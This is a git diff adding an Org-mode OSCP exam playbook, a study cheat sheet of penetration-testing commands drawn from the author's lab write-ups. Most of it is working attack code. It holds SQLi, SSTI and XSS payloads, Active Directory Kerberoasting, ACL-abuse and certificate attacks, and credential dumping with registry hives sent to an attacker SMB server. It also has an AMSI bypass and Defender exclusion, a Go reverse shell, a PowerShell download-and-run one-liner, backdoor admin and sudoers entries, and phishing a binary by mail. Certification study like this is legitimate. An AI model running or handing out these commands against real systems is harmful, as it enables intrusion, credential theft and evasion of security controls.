@@ -1,0 +1,542 @@
+#+TITLE: OSCP Playbook — Commands & Contexts
+#+AUTHOR: vincenzo113
+#+DATE: 2026-12-19
+#+OPTIONS: toc:3 num:t ^:nil
+#+STARTUP: showall
+
+# Distilled from my own writeups. Everything here is something a
+# box in this repo actually needed. Placeholders: $ip target, $lhost my VPN IP,
+# <snip> a looted secret. Single-quote looted passwords ($, *, ! are shell meta).
+
+* 0. Exam mindset & flow
+#+begin_note
+The repo's boxes are all /chains of small trust mistakes/, not single exploits.
+On the exam, assume the same: every foothold deposits the key to the next hop.
+After every shell, loot before you escalate — config files, histories,
+=netstat=, local users/groups, saved browser creds.
+#+end_note
+
+Loop, per target and per foothold:
+1. *Scan* everything (=-p-=), then service-scan the open ports.
+2. *Enumerate* each service fully before exploiting (SMB shares + users, web
+   dirs + vhosts, AD graph).
+3. *Foothold* — the material you're given IS the hint (one password + many
+   users = spray; a web shell = upgrade it; assumed-breach creds = graph).
+4. *Loot* — grep config/history, dump creds, read =whoami /all= / =sudo -l=.
+5. *Escalate* locally, then *pivot* / *reuse creds* to the next host.
+6. Re-spray every new credential/hash across every host and protocol.
+
+House rules that save exam time:
+- Keep a =notes.org= with a creds table (user : secret : where valid : rights).
+- =export ip=... $lhost=...= and reuse; put target FQDNs in =/etc/hosts= early
+  (Kerberos and TLS/SPNs need matching names).
+- Screenshot proof.txt/flag with =ipconfig=/=ip a= visible.
+- When a tool reports *every* attempt as success, its failure signal moved —
+  don't trust it (see §13).
+
+* 1. Setup & environment
+#+begin_src sh
+export ip=<target_ip>
+export lhost=<my_vpn_ip>          # tun0; check with: ip a show tun0
+echo "$ip  domain.local DC01.domain.local DC01" | sudo tee -a /etc/hosts
+#+end_src
+
+Fix Kerberos clock skew (do this reflexively on AD boxes):
+#+begin_src sh
+sudo ntpdate $ip        # or: sudo rdate -n $ip
+#+end_src
+
+* 2. Recon — port scanning
+#+begin_src sh
+# full TCP sweep then targeted service scan
+nmap -p- --min-rate 2000 -T4 -oN nmap_full $ip
+nmap -p <csv_ports> -sC -sV -oN nmap_svc $ip
+
+# rustscan one-liner (fast; feeds nmap)
+rustscan -b 500 -a $ip --top -- -sC -sV -Pn
+rustscan -b 500 -a $ip -- -sC -sV -Pn
+#+end_src
+
+#+begin_note
+Textbook DC fingerprint: 53, 88, 135, 139/445, 389/636, 3268/3269, 3389,
+5985, 9389 (ADWS). Missing 445/389 doesn't mean "safe" — ADWS (9389) exposes
+the same LDAP write primitives (see §7, SOAPy/SOAPHound).
+#+end_note
+
+* 3. SMB enumeration
+#+begin_src sh
+# null session vs Guest are DISTINCT identities — test both
+nxc smb $ip -u '' -p '' --shares
+nxc smb $ip -u 'Guest' -p '' --shares
+nxc smb $ip -u 'guest' -p '' --shares        # empty-pass guest also common
+
+# users without creds: RID brute over IPC$
+nxc smb $ip -u guest -p '' --rid-brute
+
+# with creds: shares, users, spider
+nxc smb $ip -u USER -p 'PASS' --shares
+nxc smb $ip -u USER -p 'PASS' --users-export users.txt
+nxc smb $ip -u USER -p 'PASS' -M spider_plus
+
+# browse / pull files
+smbclient //$ip/SHARE -U 'DOMAIN/USER%PASS'     # mget *
+smbclient //$ip/SHARE -N                         # null
+smbclient.py USER@$ip -no-pass
+#+end_src
+
+#+begin_note
+=nxc= flags carry over to =ldap=, =winrm=, =mssql=, =rdp=, =ssh= — spray the
+same creds across all of them (§11). =--continue-on-success= keeps going after
+the first hit when spraying a list.
+#+end_note
+
+* 4. Web enumeration
+#+begin_src sh
+# directory brute
+feroxbuster -w /usr/share/seclists/Discovery/Web-Content/directory-list-lowercase-2.3-medium.txt -u http://$ip/
+gobuster dir -u http://$ip -w /usr/share/wordlists/dirb/common.txt -x html,php,txt
+
+# vhost / subdomain fuzzing (filter the baseline length with -fw/-fs)
+ffuf -w /usr/share/seclists/Discovery/DNS/subdomains-top1million-110000.txt \
+     -H "Host: FUZZ.domain.local" -u http://domain.local -fw <baseline_words>
+
+# WordPress
+wpscan --url http://$ip --enumerate vp,u --plugins-detection aggressive --api-token <TOKEN>
+#+end_src
+
+Don't-miss checks:
+- View minified JS for a =sourceMappingURL= (=.map=) → leaks API routes/logic.
+- Add discovered vhosts/hostnames to =/etc/hosts= (apps redirect to their FQDN).
+- Default/weak logins; username == password is worth one try.
+
+* 5. Web exploitation — the recurring bugs
+** SQLi login bypass
+#+begin_src
+admin' AND 1=1 -- -
+admin' OR '1'='1' -- -
+#+end_src
+Your quote closes the app's quote; =1=1= matches all rows → logged in as the
+*first* row. =-- -= comments out the password check.
+
+** SSTI (Jinja2)
+#+begin_src
+{{7*7}}     → 49       (evaluated server-side)
+{{7*'7'}}   → 7777777  (confirms Jinja2)
+#+end_src
+Then template-engine RCE → read keys / drop a shell.
+
+** LFI / path traversal
+#+begin_src
+../../../../wp-config.php        # leaks DB creds
+#+end_src
+Unvalidated path/attribute → include. Pair with a writable drop (NFS/upload)
+to turn LFI into RCE (host a =shell.php= that =system()='s a payload).
+
+** SSRF / arbitrary file read via server-side fetch
+#+begin_src html
+<img src="file:///etc/passwd">
+<img src="http://127.0.0.1:<port>/">
+<img src="http://169.254.169.254/latest/meta-data/">
+#+end_src
+A resource inliner with no scheme allow-list = arbitrary file read, one step
+from SSRF. Rich-text editors (Jodit) are client-side only — talk to the
+endpoint (=report_html=) directly.
+
+** Username-enumeration oracle (when /login is rate-limited)
+#+begin_src sh
+# any uniqueness-enforcing endpoint (profile/username change, register) is an
+# existence oracle, usually un-throttled. -mc all + -ac because success/failure
+# both return 200; discriminator is body size, not status.
+ffuf -u "http://$ip:8080/update_profile" \
+     -b 'session=<cookie>' -H 'Content-Type: application/x-www-form-urlencoded' \
+     -d 'username=FUZZ' -w usernames.txt -mc all -ac
+#+end_src
+
+** File upload → NTLM coercion (.lnk)
+See §12 (Responder + ntlm_theft): upload a =.lnk= whose icon points to
+=\\$lhost\share= → the reviewer's host auto-authenticates → capture NTLMv2.
+
+** Stored XSS = make the victim act (not steal the cookie)
+With an =HttpOnly= cookie, inherit the session via the victim's browser:
+#+begin_src html
+<script>fetch("/api/mfa/disable",{method:"POST",credentials:"include"});</script>
+#+end_src
+
+* 6. Active Directory — enumeration (assumed breach)
+#+begin_src sh
+# validate + lay out the domain
+nxc ldap $ip -u USER -p 'PASS'
+nxc smb  $ip -u USER -p 'PASS' --users-export users.txt
+
+# BloodHound collection (pick one collector that works for the box)
+nxc ldap $ip -u USER -p 'PASS' --bloodhound --collection All --dns-server $ip
+bloodhound-ce.py -u USER -p 'PASS' -d domain.local -dc DC01.domain.local -ns $ip -c All --zip
+
+# kerberoastable / asreproastable at a glance
+nxc ldap $ip -u USER -p 'PASS' --kerberoasting kerb.txt
+nxc ldap $ip -u USER -p 'PASS' --asreproast asrep.txt
+#+end_src
+
+In BloodHound: mark owned, then read *Outbound Object Control* per hop. Each AD
+edge is one literal right (§8). BloodHound misses *local* group memberships and
+*deleted* objects — verify with =whoami /all= and =bloodyAD get writable=.
+
+* 7. AD over ADWS only (445/389 firewalled)
+#+begin_src sh
+pipx install git+https://github.com/j4s0nmo0n/Soaphound.py
+soaphound -d domain.local -u USER -p 'PASS' -dc DC01.domain.local \
+  --output-dir bloodhound -c Stealth
+# writes (shadow creds / rbcd / addcomputer) over ADWS:
+SOAPy domain.local/USER:'PASS'@DC01.domain.local --shadow-creds add --shadow-target TARGET
+#+end_src
+Closing SMB/LDAP without fixing ACLs is false security — ADWS (9389) carries
+the same write primitives.
+
+* 8. AD — Kerberos attacks
+#+begin_src sh
+# Kerberoast (SPN accounts) — fix clock skew first (§1)
+GetUserSPNs.py domain.local/USER:'PASS' -dc-ip $ip -request -outputfile kerb.txt
+hashcat -m 13100 kerb.txt /usr/share/wordlists/rockyou.txt
+
+# AS-REP roast (no preauth)
+GetNPUsers.py domain.local/ -usersfile users.txt -no-pass -dc-ip $ip
+hashcat -m 18200 asrep.txt /usr/share/wordlists/rockyou.txt
+
+# Targeted kerberoast (needs GenericWrite/GenericAll to set an SPN)
+python3 targetedKerberoast.py -v -d domain.local -u USER -p 'PASS'
+#+end_src
+
+* 9. AD — ACL abuse (each edge → one action)
+#+begin_note
+*Cheat table.* Match the BloodHound edge to the primitive:
+| Edge                | What it grants                    | Tool / action                         |
+| GenericAll          | full control → reset pw / shadow  | net rpc password / bloodyAD set pw    |
+| GenericWrite        | write attrs/SPN → targeted roast  | targetedKerberoast.py                 |
+| ForceChangePassword | reset pw w/o knowing current      | bloodyAD set password                 |
+| WriteOwner          | become owner → WriteDACL → ...    | bloodyAD set owner → add genericAll   |
+| WriteDacl           | add ACE (e.g. DCSync on domain)   | dacledit.py                           |
+| AddMember / self    | join a group → its ACLs           | bloodyAD add groupMember              |
+| msDS-KeyCredential  | shadow creds → PKINIT             | SOAPy/pywhisker --shadow-creds add    |
+#+end_note
+
+#+begin_src sh
+# password reset (GenericAll / ForceChangePassword)
+net rpc password "TARGET" "NewPassword2026" -U "domain.local"/"USER"%"PASS" -S $ip
+bloodyAD --host DC01.domain.local -d domain.local -u USER -p 'PASS' set password TARGET 'NewPass1@!'
+
+# add self to a group
+bloodyAD --host DC01.domain.local -d domain.local -u USER -p 'PASS' add groupMember 'GROUP' 'USER'
+
+# WriteOwner → owner → GenericAll → reset (4-link chain)
+bloodyAD ... set owner TARGET USER
+bloodyAD ... add genericAll TARGET USER
+bloodyAD ... set password TARGET 'NewPass1@!'
+
+# shadow credentials (GenericAll, stealthiest — no crack, no reset)
+SOAPy domain.local/USER:'PASS'@DC01.domain.local --shadow-creds add --shadow-target TARGET
+python3 PKINITtools/gettgtpkinit.py domain.local/TARGET -cert-pfx X.pfx -pfx-pass PW -dc-ip $ip t.ccache
+
+# logonHours lock (STATUS_INVALID_LOGON_HOURS) — clear it with GenericAll
+bloodyAD ... set object TARGET logonHours
+
+# restore a deleted (tombstoned) account BloodHound can't see
+bloodyAD ... set restore 'TARGET'
+bloodyAD --host DC01... -u USER -p 'PASS' get writable     # raw DACLs
+#+end_src
+
+* 10. AD CS (certipy) — ESC1 / ESC3 / ESC7
+#+begin_src sh
+# find vulnerable templates (results are RELATIVE to the auth'ing user)
+certipy-ad find -u USER@domain.local -p 'PASS' -dc-ip $ip -vulnerable -stdout
+# No LDAPS(636)? force plain LDAP:
+certipy-ad find ... -ldap-scheme ldap
+#+end_src
+
+** ESC1 — enrollee supplies subject + client auth
+#+begin_src sh
+certipy-ad req -u USER@domain.local -p 'PASS' -dc-ip $ip \
+  -target DC01.domain.local -ca 'DOMAIN-CA' -template 'VulnTemplate' \
+  -upn 'administrator@domain.local' -sid 'S-1-5-21-...-500'
+certipy-ad auth -pfx administrator.pfx -dc-ip $ip
+#+end_src
+
+** ESC3 — enrollment agent → cert on behalf of anyone
+#+begin_src sh
+certipy-ad req -u USER@domain.local -p 'PASS' -ca 'DOMAIN-CA' -template 'EnrollmentAgent' ...
+certipy-ad req -u USER@domain.local -p 'PASS' -ca 'DOMAIN-CA' -template 'User' \
+  -on-behalf-of 'DOMAIN\Administrator' -pfx USER.pfx ...
+#+end_src
+
+** PKINIT fails? fall back to Schannel LDAP shell
+#+begin_note
+=KDC_ERR_PADATA_TYPE_NOSUPP= / =KDC_ERR_KEY_EXPIRED= → the cert is still valid
+for *Schannel against LDAP* (never touches the KDC). Also: a cert is a
+credential, NOT a policy bypass — enumerate ALL members of a privileged group,
+one stale/expired account stalls the chain.
+#+end_note
+#+begin_src sh
+certipy-ad auth -pfx administrator.pfx -dc-ip $ip -ldap-shell -ldap-scheme ldap
+# inside the ldap-shell:
+add_user_to_group USER "Domain Admins"
+#+end_src
+
+* 11. Credential access & dumping
+#+begin_src sh
+# DCSync (needs replication rights / WriteDacl on domain → dacledit first)
+dacledit.py -action write -rights DCSync -principal USER \
+  -target-dn 'DC=domain,DC=local' domain.local/USER:'PASS' -dc-ip $ip
+secretsdump.py domain.local/USER:'PASS'@$ip
+nxc smb $ip -u USER -p 'PASS' --ntds --user Administrator
+
+# local SAM/LSA
+nxc smb $ip -u ADMIN -p 'PASS' --sam --lsa
+
+# Backup Operators: exfil hives via reg.py (no SeBackup in token needed)
+smbserver.py share ./share -smb2support -username op -password op
+reg.py domain.local/USER:'PASS'@$ip save -keyName 'HKLM\SAM'    -o '\\$lhost\share'
+reg.py domain.local/USER:'PASS'@$ip save -keyName 'HKLM\SYSTEM' -o '\\$lhost\share'
+secretsdump.py -sam SAM -system SYSTEM LOCAL
+
+# NTDS via IFM on the DC (SMB to DC blocked → exfil to attacker smbserver)
+cmd /c ntdsutil "activate instance ntds" "ifm" "create full C:\b" "quit" "quit"
+secretsdump.py -system SYSTEM -ntds ntds.dit LOCAL
+#+end_src
+
+** Mimikatz under Defender/AMSI (from SYSTEM)
+#+begin_src powershell
+# path exclusion is more reliable than DisableRealtimeMonitoring (tamper prot.)
+Add-MpPreference -ExclusionPath C:\Users\USER
+# in-memory AMSI bypass (split the strings so you don't trip it while typing)
+$t="System.Management.Automation.Amsi"+"Utils"; $f="amsi"+"InitFailed"
+[Ref].Assembly.GetType($t).GetField($f,'NonPublic,Static').SetValue($null,$true)
+# pass commands as ARGS (interactive prompt eats stdin in a nc shell)
+.\mimikatz.exe "privilege::debug" "sekurlsa::logonpasswords" "exit"
+#+end_src
+
+* 12. NTLM capture / relay
+#+begin_src sh
+responder -I tun0
+python3 ntlm_theft.py -g all -s $lhost -f project    # drops .lnk/.scf/...
+hashcat -a0 -m5600 ntlmv2.hash /usr/share/wordlists/rockyou.txt
+#+end_src
+NTLMv2 is challenge/response — it must be *cracked*, it is NOT pass-the-hash.
+A =.lnk= whose icon is =\\$lhost\share\x.ico= coerces auth on mere folder view.
+
+* 13. Lateral movement & credential reuse
+#+begin_src sh
+# WinRM (needs Remote Management Users or admin)
+evil-winrm -i $ip -u USER -p 'PASS'
+evil-winrm -i $ip -u USER -H '<nt_hash>'          # pass-the-hash
+
+# spray a cracked password / hash everywhere, every protocol
+nxc smb   $ip -u users.txt -p 'PASS' --continue-on-success
+nxc winrm $ip -u USER -H '<hash>'
+#+end_src
+#+begin_note
+*(Pwn3d!)* in nxc = admin on that host. WinRM(5985) and RDP(3389) are governed
+by DIFFERENT groups (Remote Management Users vs Remote Desktop Users) — a WinRM
+failure says nothing about RDP. Always try both. When a spray tool flags every
+pair valid, its failure string moved under rate-limiting — verify by hand.
+#+end_src
+
+RunasCs (spawn a shell as another *local* user you have creds for):
+#+begin_src powershell
+upload RunasCs.exe
+./RunasCs.exe LOCALUSER 'PASS' cmd.exe -r $lhost:4444
+#+end_src
+
+* 14. Pivoting & tunneling
+** chisel — reverse SOCKS (reach a network only the pivot sees)
+#+begin_src sh
+# attacker (server); --reverse is mandatory
+./chisel server -p 80 --reverse
+#+end_src
+#+begin_src powershell
+# pivot (client) — C:\Windows\Temp is writable
+./chisel.exe client $lhost:80 R:socks          # SOCKS5 on attacker 127.0.0.1:1080
+#+end_src
+#+begin_src conf
+# /etc/proxychains4.conf
+proxy_dns
+[ProxyList]
+socks5  127.0.0.1 1080
+#+end_src
+
+** chisel — single port forward (reach one internal service, e.g. a web app)
+#+begin_src powershell
+./chisel.exe client $lhost:8080 R:14123:127.0.0.1:14123
+# then browse http://127.0.0.1:14123 on the attacker
+#+end_src
+
+#+begin_note
+*Tune tools for a tunnel.* SOCKS can't carry 10 parallel threads: drop threads,
+raise timeout, and prefer a tool's native proxy over proxychains.
+#+end_note
+#+begin_src sh
+proxychains -q curl -I http://$ip
+gobuster dir --proxy socks5://127.0.0.1:1080 -u http://$ip \
+  -w /usr/share/wordlists/dirb/common.txt -x html -t 5 --timeout 30s -b 301,404
+#+end_src
+
+* 15. Windows privilege escalation
+#+begin_src powershell
+whoami /priv
+whoami /all
+#+end_src
+
+** SeImpersonate → SYSTEM (Potato family)
+#+begin_note
+=SeImpersonatePrivilege= (IIS app pool, MSSQL service, many service accounts) →
+coerce a SYSTEM service onto a named pipe, steal its token, run as SYSTEM.
+Precompiled potato .exe gets flagged — compile EfsPotato.cs on the box with the
+in-box =csc.exe=.
+#+end_note
+#+begin_src powershell
+# .NET compiler is already present
+C:\Windows\Microsoft.Net\Framework\v4.0.30319\csc.exe /platform:x86 EfsPotato.cs -nowarn:1691,618
+.\EfsPotato.exe "cmd.exe /c C:\path\reverse.exe"
+.\EfsPotato.exe whoami                     # nt authority\system
+#+end_src
+
+** Persist / enable network admin
+#+begin_src powershell
+.\EfsPotato.exe "cmd.exe /c net user pentest Password123! /add && net localgroup administrators pentest /add"
+# local admins get a filtered token over the network — flip this to use WinRM/remote SAM
+.\EfsPotato.exe 'cmd.exe /c reg add "HKLM\SOFTWARE\Microsoft\Windows\CurrentVersion\Policies\System" /v LocalAccountTokenFilterPolicy /t REG_DWORD /d 1 /f'
+#+end_src
+
+** Loot after every Windows foothold
+- config files: =putty.conf=, =*.ini=, =*.config=, scripts, =web.config=
+- saved browser creds (DPAPI on disk AND cleartext in =msedge.exe= memory)
+- =netstat -ano= for internal-only services; =Get-Process= for live sessions
+- =C:\Users\= for other local accounts; =whoami /all= for local groups
+
+* 16. Linux privilege escalation
+#+begin_src sh
+sudo -l                             # NOPASSWD binaries → GTFOBins
+getcap -r / 2>/dev/null             # cap_dac_read_search on gawk = read any file
+find / -perm -4000 -type f 2>/dev/null   # SUID
+cat ~/.bash_history                 # leaked DB/system creds, reused elsewhere
+id                                  # check euid after any SUID attempt (not whoami)
+#+end_src
+
+Common wins seen in these boxes:
+- readable/mis-permissioned SSH key → =chmod 600 id_rsa; ssh -i id_rsa user@$ip=
+- =sudo ansible-playbook= (or find/vim/awk) → arbitrary root via a controlled
+  playbook (quote the heredoc =<<'EOF'= so =(ALL)= isn't mangled):
+#+begin_src sh
+cat > p.yml <<'EOF'
+- hosts: localhost
+  tasks:
+    - shell: echo 'user ALL=(ALL) NOPASSWD:ALL' >> /etc/sudoers
+EOF
+sudo ansible-playbook p.yml ; sudo su -
+#+end_src
+- =cap_dac_read_search= on gawk → read root-only files:
+  =/usr/bin/gawk '//' /home/user/.ssh/id_rsa=
+- membership in =adm= → read restricted logs (secrets logged at DEBUG)
+- NFS: =showmount -e $ip= → a writable/exported share is a drop point
+
+* 17. MSSQL
+#+begin_src sh
+# Windows account → NTLM auth; SQL login → plain
+proxychains -q impacket-mssqlclient USER:'PASS'@$ip -windows-auth
+mssqlclient.py 'domain.local/USER:PASS'@$ip -windows-auth
+#+end_src
+#+begin_src sql
+-- impersonation privesc inside the engine
+enum_impersonate
+exec_as_login sa
+-- command exec as the service account
+EXEC sp_configure 'Show Advanced Options',1; RECONFIGURE;
+EXEC sp_configure 'xp_cmdshell',1; RECONFIGURE;
+EXEC master..xp_cmdshell 'whoami';
+-- coerce auth → steal the SERVICE ACCOUNT's NTLMv2 (Responder listening)
+EXEC xp_dirtree '\\$lhost\share';
+#+end_src
+
+* 18. Payloads, transfers & AV evasion
+** Custom Go reverse shell (beats signatured payloads under Defender)
+#+begin_src go
+package main
+import ( "net"; "os/exec" )
+func main() {
+    c,_ := net.Dial("tcp","LHOST:443")
+    cmd := exec.Command("powershell")
+    cmd.Stdin=c; cmd.Stdout=c; cmd.Stderr=c; cmd.Run()
+}
+#+end_src
+#+begin_src sh
+GOOS=windows GOARCH=amd64 CGO_ENABLED=0 go build -o reverse.exe reverse.go
+#+end_src
+
+** Listeners & msfvenom (when you need meterpreter features, e.g. screenshot)
+#+begin_src sh
+nc -lvnp 443
+penelope -p 443                       # auto-upgrades PTY, multi-session
+msfvenom -p windows/x64/meterpreter/reverse_tcp LHOST=$lhost LPORT=443 -f exe > s.exe
+#+end_src
+
+** Encode a PowerShell one-liner for a web shell (UTF-16LE base64)
+#+begin_src sh
+printf '%s' 'IWR http://$lhost/reverse.exe -OutFile $env:TEMP\r.exe; Start-Process $env:TEMP\r.exe' \
+  | iconv -f UTF-8 -t UTF-16LE | base64 -w 0
+# use: powershell.exe -e <BASE64>
+#+end_src
+
+** File transfer
+#+begin_src sh
+python3 -m http.server 80            # attacker
+#+end_src
+#+begin_src powershell
+# target — IWR does NOT create the dest folder; use a writable one
+Invoke-WebRequest -Uri http://$lhost/x.exe -OutFile $env:TEMP\x.exe
+# always-writable: $env:TEMP $env:USERPROFILE $env:APPDATA $env:LOCALAPPDATA $env:PUBLIC
+#+end_src
+
+** Mail delivery (phishing a binary through a mail server)
+#+begin_src sh
+swaks --to victim@host --from me@host --server host --port 25 \
+  --auth LOGIN --auth-user me@host --auth-password 'PASS' \
+  --header 'Subject: doc' --body 'see attached' \
+  --attach-type application/octet-stream --attach @reverse.exe
+#+end_src
+
+* 19. Cracking reference
+#+begin_src sh
+hashcat -m 13100 kerb.txt  rockyou.txt      # TGS-REP (kerberoast)
+hashcat -m 18200 asrep.txt rockyou.txt      # AS-REP
+hashcat -m 1000  nt.txt    rockyou.txt      # NTLM
+hashcat -m 5600  ntlmv2.txt rockyou.txt     # NetNTLMv2 (Responder)
+hashcat -m 3200  bcrypt.txt rockyou.txt     # bcrypt
+
+keepass2john Database.kdb > h ; john h --wordlist=rockyou.txt
+pdf2john "doc.pdf"         > h ; john h --wordlist=rockyou.txt
+#+end_src
+
+* 20. Pitfalls I keep hitting (read before you rage)
+- *Clock skew* (=KRB_AP_ERR_SKEW=) → =ntpdate $dc= before any Kerberos.
+- *No LDAPS (636)* → add =-ldap-scheme ldap= to certipy.
+- *PKINIT unsupported/expired* → certipy =-ldap-shell= (Schannel).
+- *certipy "vulnerable" is user-relative* → enumerate as the principal holding
+  the right; a base user often can't enroll on the ESC1 template.
+- *BloodHound is partial & dated* → misses local groups + deleted objects;
+  re-collect after you change the domain; use =bloodyAD get writable=.
+- *WinRM != RDP* → different groups; try both channels.
+- *A tool reporting all-success* → its failure signal moved (rate-limit /
+  changed response); don't key hydra/ffuf on a string that isn't there — use
+  =-ac= / match on size.
+- *IWR* doesn't create directories and won't do https to a plain python server.
+- *whoami vs id* after SUID tricks — check the euid with =id=.
+- *Shell-quote looted creds* — =$=, =*=, =!= get mangled unqualified.
+- *Backup Operators* — you don't need =SeBackupPrivilege= enabled in the token;
+  =reg.py= does it server-side.
+
+* 21. Tool index
+=nmap=, =rustscan=, =nxc (NetExec)=, =smbclient(.py)=, =feroxbuster=,
+=gobuster=, =ffuf=, =wpscan=, =responder=, =ntlm_theft=, =hashcat=, =john=,
+=impacket= (=GetUserSPNs=, =GetNPUsers=, =secretsdump=, =reg=, =dacledit=,
+=getST=, =smbserver=, =mssqlclient=), =bloodhound-ce.py= / =SOAPHound= /
+=SOAPy=, =bloodyAD=, =certipy-ad=, =evil-winrm=, =RunasCs=, =chisel=,
+=proxychains=, =penelope=, =msfvenom=, =swaks=, =keepass2john=, =pdf2john=,
+=EfsPotato=, =mimikatz=.
